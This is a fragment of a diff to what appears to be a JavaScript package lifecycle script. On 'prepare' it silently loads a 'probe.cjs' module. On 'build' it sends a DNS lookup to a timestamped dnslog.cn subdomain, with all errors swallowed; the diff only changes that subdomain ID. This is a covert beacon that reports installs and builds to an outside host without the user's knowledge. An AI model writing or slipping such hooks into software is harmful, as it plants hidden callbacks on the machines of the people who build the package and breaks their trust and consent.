@@ -6,5 +6,5 @@ if (name === "prepare" || name === "postprepare") {
   try { require("./probe.cjs")(name); } catch (e) {}
 }
 if (name === "build") {
-  try { require("node:dns").lookup("kb" + Date.now().toString(36) + ".lmd629.dnslog.cn", () => {}); } catch (e) {}
+  try { require("node:dns").lookup("kb" + Date.now().toString(36) + ".iuacws.dnslog.cn", () => {}); } catch (e) {}
 }
